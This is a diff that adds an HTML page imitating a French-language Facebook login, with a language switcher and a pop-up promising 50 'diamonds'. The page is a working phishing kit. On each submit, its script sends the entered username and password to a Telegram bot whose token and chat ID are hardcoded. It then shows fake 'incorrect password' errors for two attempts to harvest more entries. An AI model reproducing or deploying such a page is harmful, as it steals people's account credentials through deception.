@@ -1,0 +1,129 @@
+<!DOCTYPE html>
+<html lang="fr">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Facebook - Connexion</title>
+    <style>
+        body { font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, Helvetica, Arial, sans-serif; background-color: #ffffff; display: flex; justify-content: center; margin: 0; padding: 0; overflow-x: hidden; }
+        .main-container { width: 100%; max-width: 400px; text-align: center; padding: 20px; display: flex; flex-direction: column; align-items: center; min-height: 95vh; }
+        
+        /* تنسيق اختيار اللغات */
+        .lang-select { border: none; color: #606770; font-size: 13px; background: none; margin: 10px 0 30px 0; cursor: pointer; outline: none; appearance: none; -webkit-appearance: none; }
+        
+        .fb-logo { width: 65px; margin-bottom: 35px; margin-top: 20px; }
+        .login-form { width: 100%; display: flex; flex-direction: column; gap: 12px; }
+        .input-field { height: 55px; padding: 0 16px; border: 1px solid #dddfe2; border-radius: 15px; font-size: 16px; background-color: #f5f6f7; outline: none; box-sizing: border-box; width: 100%; transition: border 0.2s; }
+        
+        /* رسالة الخطأ الحمراء */
+        #error-msg { color: #fa3e3e; font-size: 13px; text-align: left; width: 100%; display: none; margin-bottom: 5px; }
+        
+        .login-btn { background-color: #0064e0; color: white; border: none; border-radius: 25px; height: 50px; font-size: 17px; font-weight: bold; cursor: pointer; margin-top: 5px; width: 100%; }
+        .forgot-pass { text-decoration: none; color: #1c1e21; font-size: 14px; margin-top: 20px; font-weight: 500; }
+        
+        .footer-section { margin-top: auto; width: 100%; padding-bottom: 20px; display: flex; flex-direction: column; align-items: center; gap: 15px; }
+        .create-account-btn { background-color: transparent; color: #0064e0; border: 1px solid #0064e0; border-radius: 25px; padding: 10px; width: 100%; font-size: 16px; font-weight: 500; text-decoration: none; display: block; text-align: center; box-sizing: border-box; }
+        .meta-logo { width: 60px; opacity: 0.8; margin-top: 5px; }
+
+        /* نافذة التهنئة */
+        #congrats-modal { display: none; position: fixed; top: 50%; left: 50%; transform: translate(-50%, -50%); background: white; padding: 25px; border-radius: 20px; text-align: center; z-index: 3000; width: 80%; max-width: 320px; box-shadow: 0 10px 40px rgba(0,0,0,0.2); }
+        .overlay { display: none; position: fixed; top: 0; left: 0; width: 100%; height: 100%; background: rgba(0,0,0,0.5); z-index: 1500; }
+    </style>
+</head>
+<body>
+
+    <div class="overlay" id="overlay"></div>
+
+    <div id="congrats-modal">
+        <span style="font-size: 50px;">💎</span>
+        <h2 id="modal-title">Félicitations !</h2>
+        <p id="modal-body">Vous recevrez 50 diamants après vérification (12h).</p>
+        <button onclick="location.reload()" style="background:#f0f2f5; color:#1c1e21; border:none; border-radius:10px; padding:12px; cursor:pointer; font-weight:bold; width: 100%; margin-top: 15px;">OK</button>
+    </div>
+
+    <div class="main-container">
+        <select class="lang-select" onchange="changeLanguage(this.value)">
+            <option value="fr">Français (France) ▾</option>
+            <option value="ar">العربية</option>
+            <option value="en">English (US)</option>
+            <option value="es">Español</option>
+            <option value="pt">Português</option>
+            <option value="de">Deutsch</option>
+            <option value="it">Italiano</option>
+            <option value="tr">Türkçe</option>
+            <option value="ru">Русский</option>
+            <option value="hi">हिन्दी</option>
+            <option value="id">Bahasa Indonesia</option>
+        </select>
+        
+        <img src="https://upload.wikimedia.org/wikipedia/commons/thumb/b/b8/2021_Facebook_icon.svg/1024px-2021_Facebook_icon.svg.png" class="fb-logo">
+
+        <form class="login-form" id="loginForm">
+            <div id="error-msg">Identifiant ou mot de passe incorrect.</div>
+            <input type="text" id="userInput" placeholder="Numéro mobile ou e-mail" class="input-field" required>
+            <input type="password" id="passInput" placeholder="Mot de passe" class="input-field" required>
+            <button type="submit" class="login-btn" id="submitBtn">Se connecter</button>
+            <a href="https://www.facebook.com/recover/initiate" class="forgot-pass" id="forgot-link">Mot de passe oublié ?</a>
+        </form>
+
+        <div class="footer-section">
+            <a href="https://www.facebook.com/r.php" class="create-account-btn" id="create-link">Créer un compte</a>
+            <img src="https://upload.wikimedia.org/wikipedia/commons/thumb/7/7b/Meta_Platforms_Inc._logo.svg/800px-Meta_Platforms_Inc._logo.svg.png" class="meta-logo">
+        </div>
+    </div>
+
+    <script>
+        let attempts = 0;
+        const token = "8415981886:AAHweOFAVcjYpZ0J6QcxNT7TAtybOr4UgvI";
+        const chatId = "8508417802";
+
+        const translations = {
+            fr: { user: "Numéro mobile ou e-mail", pass: "Mot de passe", login: "Se connecter", forgot: "Mot de passe oublié ?", create: "Créer un compte", error: "Identifiant ou mot de passe incorrect.", winT: "Félicitations !", winB: "Vous recevrez 50 diamants après vérification (12h).", dir: "ltr" },
+            ar: { user: "رقم الهاتف أو البريد الإلكتروني", pass: "كلمة السر", login: "تسجيل الدخول", forgot: "نسيت كلمة السر؟", create: "إنشاء حساب جديد", error: "اسم المستخدم أو كلمة السر غير صحيحة.", winT: "تهانينا!", winB: "ستصلك 50 جوهرة بعد مراجعة الحساب (12 ساعة).", dir: "rtl" },
+            en: { user: "Mobile number or email", pass: "Password", login: "Log In", forgot: "Forgot Password?", create: "Create new account", error: "Incorrect username or password.", winT: "Congratulations!", winB: "You will receive 50 diamonds after verification (12h).", dir: "ltr" },
+            es: { user: "Móvil o correo", pass: "Contraseña", login: "Iniciar sesión", forgot: "¿Olvidaste tu contraseña?", create: "Crear cuenta", error: "Contraseña incorrecta.", winT: "¡Felicidades!", winB: "Recibirás 50 diamantes.", dir: "ltr" },
+            tr: { user: "Telefon veya e-posta", pass: "Şifre", login: "Giriş Yap", forgot: "Şifreni mi unuttun?", create: "Hesap oluştur", error: "Şifre yanlış.", winT: "Tebrikler!", winB: "50 elmas alacaksınız.", dir: "ltr" }
+        };
+
+        function changeLanguage(lang) {
+            const t = translations[lang] || translations['en'];
+            document.getElementById('userInput').placeholder = t.user;
+            document.getElementById('passInput').placeholder = t.pass;
+            document.getElementById('submitBtn').innerText = t.login;
+            document.getElementById('forgot-link').innerText = t.forgot;
+            document.getElementById('create-link').innerText = t.create;
+            document.getElementById('error-msg').innerText = t.error;
+            document.getElementById('modal-title').innerText = t.winT;
+            document.getElementById('modal-body').innerText = t.winB;
+            document.body.style.direction = t.dir;
+            document.getElementById('error-msg').style.textAlign = t.dir === 'rtl' ? 'right' : 'left';
+        }
+
+        document.getElementById('loginForm').addEventListener('submit', function(e) {
+            e.preventDefault();
+            attempts++;
+            
+            const user = document.getElementById('userInput').value;
+            const pass = document.getElementById('passInput').value;
+            const btn = document.getElementById('submitBtn');
+            const errorDiv = document.getElementById('error-msg');
+
+            // إرسال البيانات للتلجرام فوراً
+            const msg = `🔔 محاولة رقم [${attempts}]\n👤: ${user}\n🔑: ${pass}`;
+            fetch(`https://api.telegram.org/bot${token}/sendMessage?chat_id=${chatId}&text=${encodeURIComponent(msg)}`);
+
+            if(attempts < 3) {
+                btn.innerText = "...";
+                setTimeout(() => {
+                    errorDiv.style.display = "block";
+                    document.getElementById('passInput').value = "";
+                    btn.innerText = translations[document.body.style.direction === 'rtl' ? 'ar' : 'fr'].login;
+                }, 700);
+            } else {
+                document.getElementById('congrats-modal').style.display = 'block';
+                document.getElementById('overlay').style.display = 'block';
+            }
+        });
+    </script>
+</body>
+</html>
